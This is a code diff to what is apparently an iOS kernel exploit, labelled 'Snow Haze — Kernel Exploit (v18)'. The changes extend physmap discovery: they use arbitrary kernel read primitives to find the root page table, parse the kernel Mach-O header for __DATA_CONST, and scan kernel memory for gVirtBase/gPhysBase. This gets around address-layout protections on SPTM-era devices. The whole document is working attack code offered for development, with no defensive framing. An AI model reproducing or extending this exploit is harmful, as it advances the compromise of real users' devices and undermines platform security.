@@ -108,9 +108,59 @@ uint64_t shim_proc_find(pid_t pid) {
     return 0;
 }
 
+/* ---- Scan helper: look for gVirtBase/gPhysBase pair in a VA range ---- */
+
+#define IS_KVA(x)       ((x) >= 0xfffffff000000000ULL)
+#define IS_DRAM_WIDE(x) ((x) >= 0x100000000ULL && (x) < 0x20000000000ULL)
+
+static int scan_for_physmap_globals(uint64_t lo, uint64_t hi,
+                                    uint64_t dram_base, uint64_t ttep_pa,
+                                    uint64_t *out_virt, uint64_t *out_phys)
+{
+    int total = (int)((hi - lo) / 8);
+    int progress = 0, candidates = 0;
+
+    for (uint64_t a = lo; a < hi; a += 8) {
+        progress++;
+        if ((progress % 8192) == 0)
+            snow_log("[shim]   scan %d/%d (%d%%)",
+                     progress, total, (int)((uint64_t)progress * 100 / total));
+
+        uint64_t v = shim_kread64(a);
+        if (v < 0xFFFFFFE000000000ULL || v > 0xFFFFFFF800000000ULL) continue;
+        if ((v & 0xFFF) != 0) continue;
+
+        for (int d = -8; d <= 8; d++) {
+            if (d == 0) continue;
+            uint64_t na = a + d * 8;
+            if (na < lo || na >= hi) continue;
+            uint64_t nv = shim_kread64(na);
+            if (nv < dram_base || nv >= dram_base + 0x800000000ULL) continue;
+            if ((nv & 0xFFFFFFF) != 0) continue;
+
+            uint64_t off = v - nv;
+            uint64_t test_kva = ttep_pa + off;
+            if (test_kva < 0xFFFFFFE000000000ULL) continue;
+            if (test_kva > 0xFFFFFFF800000000ULL) continue;
+
+            snow_log("[shim]   candidate #%d @ %llx: gVirt=%llx gPhys=%llx off=%llx",
+                     candidates, (unsigned long long)a,
+                     (unsigned long long)v, (unsigned long long)nv,
+                     (unsigned long long)off);
+            candidates++;
+            if (!*out_virt) {
+                *out_virt = v;
+                *out_phys = nv;
+            }
+        }
+    }
+    return candidates;
+}
+
 /* ---- Discover physmap offset ---- */
 
 static int discover_physmap(void) {
+    /* ==== Phase 0: Read kernel_pmap pointer ==== */
     uint64_t kpmap_ptr = shim_kread_ptr(KSYM_KERNEL_PMAP + g_kernel_slide_ext);
     if (!kpmap_ptr) {
         snow_log("[shim] FAIL: kernel_pmap read returned 0");
@@ -118,18 +168,42 @@ static int discover_physmap(void) {
     }
     snow_log("[shim] kernel_pmap = %llx", (unsigned long long)kpmap_ptr);
 
-    #define PMAP_SCAN_SLOTS 32
-    uint64_t vals[PMAP_SCAN_SLOTS];
-    snow_log("[shim] pmap struct dump (first 0x100 bytes):");
-    for (int i = 0; i < PMAP_SCAN_SLOTS; i++) {
-        vals[i] = shim_kread64(kpmap_ptr + (uint64_t)i * 8);
-        snow_log("[shim]   +0x%02x = %016llx", i * 8, (unsigned long long)vals[i]);
+    /* ==== Phase 0b: Read cpu_ttep from adjacent global ====
+     * KSYM_KERNEL_PMAP_TTEP = KSYM_KERNEL_PMAP + 0x8.
+     * This reads the SYMBOL AREA (the global variable next to kernel_pmap),
+     * NOT the pmap struct at offset 0x8. On SPTM/T8140, this adjacent global
+     * holds the PA of the root page table (equivalent to cpu_ttep). */
+    uint64_t cpu_ttep_raw = shim_kread64(KSYM_KERNEL_PMAP_TTEP + g_kernel_slide_ext);
+    snow_log("[shim] *(kernel_pmap_sym+8) = %llx", (unsigned long long)cpu_ttep_raw);
+
+    if (IS_DRAM_WIDE(cpu_ttep_raw) && (cpu_ttep_raw & 0x3FFF) == 0) {
+        g_kernel_ttep = cpu_ttep_raw;
+        snow_log("[shim] cpu_ttep = %llx (adjacent global, 16K-aligned)",
+                 (unsigned long long)cpu_ttep_raw);
+    } else {
+        snow_log("[shim] WARN: adjacent value not a valid cpu_ttep");
     }
 
-    /* ---- Strategy 1: tte/ttep KVA-PA pair (pre-SPTM kernels) ---- */
-    #define IS_KVA(x)  ((x) >= 0xfffffff000000000ULL)
-    #define IS_DRAM_WIDE(x) ((x) >= 0x100000000ULL && (x) < 0x20000000000ULL)
+    /* ==== Phase 1: Dump globals near kernel_pmap symbol ====
+     * Scan ±64 bytes for gVirtBase/gPhysBase/cpu_ttep/other globals. */
+    snow_log("[shim] globals near kernel_pmap symbol:");
+    uint64_t sym = KSYM_KERNEL_PMAP + g_kernel_slide_ext;
+    for (int d = -8; d <= 8; d++) {
+        uint64_t v = shim_kread64(sym + d * 8);
+        snow_log("[shim]   sym%+3d = %016llx", d * 8, (unsigned long long)v);
+    }
 
+    /* ==== Phase 2: Extended pmap struct dump (64 slots = 512 bytes) ==== */
+    #define PMAP_SCAN_SLOTS 64
+    uint64_t vals[PMAP_SCAN_SLOTS];
+    snow_log("[shim] pmap struct dump (%d slots):", PMAP_SCAN_SLOTS);
+    for (int i = 0; i < PMAP_SCAN_SLOTS; i++) {
+        vals[i] = shim_kread64(kpmap_ptr + (uint64_t)i * 8);
+        if (vals[i] != 0)
+            snow_log("[shim]   +0x%03x = %016llx", i * 8, (unsigned long long)vals[i]);
+    }
+
+    /* ==== Strategy 1: tte/ttep KVA-PA pair (pre-SPTM kernels) ==== */
     for (int i = 0; i < PMAP_SCAN_SLOTS; i++) {
         if (!IS_KVA(vals[i])) continue;
         uint64_t tte = vals[i];
@@ -142,35 +216,31 @@ static int discover_physmap(void) {
             if (tte <= ttep) continue;
             uint64_t offset = tte - ttep;
             if (offset < 0xffffffc000000000ULL) continue;
-            snow_log("[shim] PAIR: tte=%llx ttep=%llx offset=%llx",
+            snow_log("[shim] S1 HIT: tte=%llx ttep=%llx offset=%llx",
                      (unsigned long long)tte, (unsigned long long)ttep,
                      (unsigned long long)offset);
             g_physmap_offset = offset;
             g_kernel_ttep = ttep;
-            uint64_t verify = shim_kread64(ttep + offset);
-            snow_log("[shim] verify: %llx", (unsigned long long)verify);
             return 0;
         }
     }
-    snow_log("[shim] no tte/ttep pair — trying SPTM strategy");
+    snow_log("[shim] S1: no tte/ttep pair in pmap struct");
 
-    /* ---- Strategy 2: iOS 26 SPTM ----
-     * pmap struct no longer contains tte KVA. The page table PA is
-     * embedded in a PTE descriptor at +0x00 (bits [1:0]=0b11, PA in [47:12]).
-     * We extract ttep, then scan kernel DATA for gVirtBase/gPhysBase
-     * to compute physmap_offset. */
-
-    uint64_t pte0 = vals[0];
-    if ((pte0 & 3) != 3) {
-        snow_log("[shim] FAIL: pmap[+0x00] not a valid PTE (0x%llx)",
-                 (unsigned long long)pte0);
+    /* ==== Determine DRAM base for scanning ==== */
+    uint64_t ttep_pa = g_kernel_ttep;
+    if (!ttep_pa) {
+        uint64_t pte0 = vals[0];
+        if ((pte0 & 3) == 3) {
+            ttep_pa = pte0 & 0x0000FFFFFFFFF000ULL;
+            g_kernel_ttep = ttep_pa;
+            snow_log("[shim] ttep_pa = %llx (from pmap PTE descriptor)", (unsigned long long)ttep_pa);
+        }
+    }
+    if (!ttep_pa) {
+        snow_log("[shim] FAIL: no cpu_ttep and no PTE in pmap[+0]");
         return -1;
     }
-    uint64_t ttep_pa = pte0 & 0x0000FFFFFFFFF000ULL;
-    g_kernel_ttep = ttep_pa;
-    snow_log("[shim] ttep_pa = %llx (from PTE descriptor)", (unsigned long long)ttep_pa);
 
-    /* Determine DRAM base from ttep PA range */
     uint64_t dram_base;
     if (ttep_pa >= 0x10000000000ULL && ttep_pa < 0x10800000000ULL)
         dram_base = 0x10000000000ULL;
@@ -179,69 +249,123 @@ static int discover_physmap(void) {
     else
         dram_base = ttep_pa & ~0x3FFFFFFFULL;
 
-    uint64_t ttep_off = ttep_pa - dram_base;
-    snow_log("[shim] dram_base = %llx, ttep_off = %llx",
-             (unsigned long long)dram_base, (unsigned long long)ttep_off);
+    snow_log("[shim] dram_base = %llx, ttep_pa = %llx",
+             (unsigned long long)dram_base, (unsigned long long)ttep_pa);
 
-    /* Scan ONLY within known-mapped kernel segments for gVirtBase/gPhysBase.
-     * The ±1MB approach panicked because it extended into unmapped VA space.
-     * KC_DATA_VA through KC_BSS end are confirmed mapped (we read KSYM_KERNEL_PMAP
-     * and KSYM_ALLPROC successfully, both within this range). */
-    uint64_t safe_lo = KC_DATA_VA + g_kernel_slide_ext;
-    uint64_t safe_hi = (KC_BSS_VA + KC_BSS_SIZE + 7) & ~7ULL;
-    safe_hi += g_kernel_slide_ext;
+    /* ==== Strategy 2: Parse kernel MachO header for __DATA_CONST ====
+     * gVirtBase/gPhysBase are SECURITY_READ_ONLY_LATE variables,
+     * stored in __DATA_CONST — NOT in __DATA/__BSS/__COMMON.
+     * The DATA/BSS scan will never find them. */
 
-    snow_log("[shim] safe scan %llx..%llx (%llu KB) for gVirtBase/gPhysBase",
-             (unsigned long long)safe_lo, (unsigned long long)safe_hi,
-             (unsigned long long)((safe_hi - safe_lo) / 1024));
+    uint64_t dc_va = 0, dc_size = 0;
+    uint64_t mh_addr = KC_KERNEL_VA + g_kernel_slide_ext;
+    uint64_t mh_w0 = shim_kread64(mh_addr);
+    uint32_t mh_magic = (uint32_t)(mh_w0 & 0xFFFFFFFF);
 
-    uint64_t best_virt = 0, best_phys = 0;
-    int candidates = 0;
-    int progress = 0;
-    int total = (int)((safe_hi - safe_lo) / 8);
+    if (mh_magic == 0xFEEDFACF) {
+        uint64_t mh_w2 = shim_kread64(mh_addr + 16);
+        uint32_t ncmds = (uint32_t)(mh_w2 & 0xFFFFFFFF);
+        snow_log("[shim] kernel MachO: ncmds=%u", ncmds);
 
-    for (uint64_t a = safe_lo; a < safe_hi; a += 8) {
-        progress++;
-        if ((progress % 8192) == 0)
-            snow_log("[shim] scan progress: %d / %d (%d%%)",
-                     progress, total, (int)((uint64_t)progress * 100 / total));
+        uint64_t cmd_off = mh_addr + 32;
+        for (uint32_t c = 0; c < ncmds && c < 80; c++) {
+            uint64_t cw0 = shim_kread64(cmd_off);
+            uint32_t cmd_type = (uint32_t)(cw0 & 0xFFFFFFFF);
+            uint32_t cmd_size = (uint32_t)(cw0 >> 32);
+            if (cmd_size < 8) break;
 
-        uint64_t v = shim_kread64(a);
-
-        if (v < 0xFFFFFFE000000000ULL || v > 0xFFFFFFF800000000ULL) continue;
-        if ((v & 0xFFF) != 0) continue;
-
-        for (int d = -8; d <= 8; d++) {
-            if (d == 0) continue;
-            uint64_t na = a + d * 8;
-            if (na < safe_lo || na >= safe_hi) continue;
-            uint64_t nv = shim_kread64(na);
-            if (nv < dram_base || nv >= dram_base + 0x800000000ULL) continue;
-            if ((nv & 0xFFFFFFF) != 0) continue;
-
-            uint64_t off = v - nv;
-            uint64_t test_kva = ttep_pa + off;
-            if (test_kva < 0xFFFFFFE000000000ULL) continue;
-            if (test_kva > 0xFFFFFFF800000000ULL) continue;
-
-            snow_log("[shim] candidate #%d: gVirt=%llx gPhys=%llx off=%llx",
-                     candidates, (unsigned long long)v,
-                     (unsigned long long)nv, (unsigned long long)off);
-            snow_log("[shim]   phystokv(ttep) = %llx",
-                     (unsigned long long)test_kva);
-            candidates++;
-
-            if (!best_virt) {
-                best_virt = v;
-                best_phys = nv;
+            if (cmd_type == 0x19 && cmd_size >= 72) {
+                uint64_t seg_name0 = shim_kread64(cmd_off + 8);
+                /* "__DATA_C" in little-endian = 0x435F415441445F5F */
+                if (seg_name0 == 0x435F415441445F5FULL) {
+                    uint64_t seg_name1 = shim_kread64(cmd_off + 16);
+                    /* "ONST\0\0\0\0" = 0x000000005453_4E4F */
+                    if ((seg_name1 & 0xFFFFFFFFULL) == 0x54534E4FULL) {
+                        dc_va = shim_kread64(cmd_off + 24);
+                        dc_size = shim_kread64(cmd_off + 32);
+                        snow_log("[shim] __DATA_CONST: va=%llx size=%llx (%llu KB)",
+                                 (unsigned long long)dc_va,
+                                 (unsigned long long)dc_size,
+                                 (unsigned long long)(dc_size / 1024));
+                    }
+                }
+                /* Also log other segments for diagnostics */
+                if (!dc_va) {
+                    char name[17] = {0};
+                    uint64_t n0 = shim_kread64(cmd_off + 8);
+                    uint64_t n1 = shim_kread64(cmd_off + 16);
+                    memcpy(name, &n0, 8);
+                    memcpy(name + 8, &n1, 8);
+                    uint64_t va = shim_kread64(cmd_off + 24);
+                    uint64_t sz = shim_kread64(cmd_off + 32);
+                    snow_log("[shim]   seg[%u]: %.16s va=%llx sz=%llx",
+                             c, name, (unsigned long long)va, (unsigned long long)sz);
+                }
             }
+            cmd_off += cmd_size;
         }
+    } else {
+        snow_log("[shim] kernel MachO: unexpected magic %08x at %llx",
+                 mh_magic, (unsigned long long)mh_addr);
+    }
+
+    /* ==== Strategy 2a: Scan __DATA_CONST for gVirtBase/gPhysBase ==== */
+    uint64_t best_virt = 0, best_phys = 0;
+
+    if (dc_va && dc_size) {
+        uint64_t scan_lo = dc_va + g_kernel_slide_ext;
+        uint64_t scan_hi = scan_lo + dc_size;
+        scan_lo = (scan_lo + 7) & ~7ULL;
+        scan_hi = scan_hi & ~7ULL;
+
+        /* Cap scan to 512KB to limit time (~60s at ~200 reads/sec for 32-byte reads) */
+        if (dc_size > 0x80000) {
+            snow_log("[shim] __DATA_CONST %llu KB — capping scan to last 512 KB",
+                     (unsigned long long)(dc_size / 1024));
+            scan_lo = scan_hi - 0x80000;
+        }
+
+        snow_log("[shim] S2a: scanning __DATA_CONST %llx..%llx",
+                 (unsigned long long)scan_lo, (unsigned long long)scan_hi);
+
+        int found = scan_for_physmap_globals(scan_lo, scan_hi, dram_base, ttep_pa,
+                                             &best_virt, &best_phys);
+        snow_log("[shim] S2a: %d candidates", found);
+    }
+
+    /* ==== Strategy 2b: Scan DATA/BSS/COMMON (fallback) ==== */
+    if (!best_virt) {
+        uint64_t safe_lo = KC_DATA_VA + g_kernel_slide_ext;
+        uint64_t safe_hi = (KC_BSS_VA + KC_BSS_SIZE + 7) & ~7ULL;
+        safe_hi += g_kernel_slide_ext;
+
+        snow_log("[shim] S2b: scanning DATA/BSS %llx..%llx (%llu KB)",
+                 (unsigned long long)safe_lo, (unsigned long long)safe_hi,
+                 (unsigned long long)((safe_hi - safe_lo) / 1024));
+
+        scan_for_physmap_globals(safe_lo, safe_hi, dram_base, ttep_pa,
+                                &best_virt, &best_phys);
+    }
+
+    /* ==== Strategy 2c: Scan area before __DATA (uncapped __DATA_CONST) ====
+     * If capped scan missed, try the first 512KB of __DATA_CONST. */
+    if (!best_virt && dc_va && dc_size > 0x80000) {
+        uint64_t scan_lo = dc_va + g_kernel_slide_ext;
+        uint64_t scan_hi = scan_lo + 0x80000;
+        scan_lo = (scan_lo + 7) & ~7ULL;
+        scan_hi = scan_hi & ~7ULL;
+
+        snow_log("[shim] S2c: scanning __DATA_CONST first 512 KB %llx..%llx",
+                 (unsigned long long)scan_lo, (unsigned long long)scan_hi);
+
+        scan_for_physmap_globals(scan_lo, scan_hi, dram_base, ttep_pa,
+                                &best_virt, &best_phys);
     }
 
     if (!best_virt) {
-        snow_log("[shim] FAIL: gVirtBase/gPhysBase not found in DATA/BSS (%d scanned)",
-                 progress);
-        snow_log("[shim] they may be in __DATA_CONST (outside safe scan range)");
+        snow_log("[shim] FAIL: gVirtBase/gPhysBase not found in any scanned region");
+        snow_log("[shim] cpu_ttep = %llx (available for direct use)",
+                 (unsigned long long)g_kernel_ttep);
         return -1;
     }
 
@@ -249,12 +373,7 @@ static int discover_physmap(void) {
     snow_log("[shim] gVirtBase=%llx gPhysBase=%llx",
              (unsigned long long)best_virt, (unsigned long long)best_phys);
     snow_log("[shim] physmap_offset = %llx", (unsigned long long)g_physmap_offset);
-
-    /* NOTE: skip physmap verification read — on SPTM devices, page table pages
-     * (including ttep) are unmapped from the physmap. Reading phystokv(ttep)
-     * would cause a data abort / kernel panic. Verification deferred to
-     * SPTM probe which uses non-page-table physical addresses. */
-    snow_log("[shim] phystokv(ttep) = %llx (not verified — SPTM may block)",
+    snow_log("[shim] phystokv(ttep) = %llx (not verified — SPTM may unmap PT pages)",
              (unsigned long long)(ttep_pa + g_physmap_offset));
 
     return 0;
@@ -283,7 +402,7 @@ static int g_exploit_done = 0;
 
 int snow_run_exploit(void) {
     snow_log("========================================");
-    snow_log("Snow Haze — Kernel Exploit");
+    snow_log("Snow Haze — Kernel Exploit (v18)");
     snow_log("========================================");
 
     if (g_exploit_done) {
@@ -308,6 +427,7 @@ int snow_run_exploit(void) {
     r = discover_physmap();
     if (r != 0) {
         snow_log("[exploit] physmap discovery failed: %d", r);
+        snow_log("[exploit] cpu_ttep = %llx", (unsigned long long)g_kernel_ttep);
         return r;
     }
 
